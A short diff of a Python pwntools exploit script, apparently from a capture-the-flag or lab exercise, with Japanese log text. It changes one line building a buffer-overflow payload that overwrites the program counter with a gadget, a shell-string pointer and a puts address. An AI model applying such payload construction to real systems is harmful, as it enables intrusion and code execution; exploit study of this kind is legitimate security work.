@@ -57,7 +57,7 @@ def run() -> bool:
             if blocked:
                 log.info("scanf 版なら切れていたアドレス: " + ", ".join(blocked))
 
-        payload = flat(b"A" * OFF_PC_READ, p32(gadget), p32(sh), p32(0), p32(puts))
+        payload = flat_arch(b"A" * OFF_PC_READ, p32(gadget), p32(sh), p32(0), p32(puts))
         io.sendline(payload)
         io.shutdown("send")
         out = io.recvall(timeout=8)
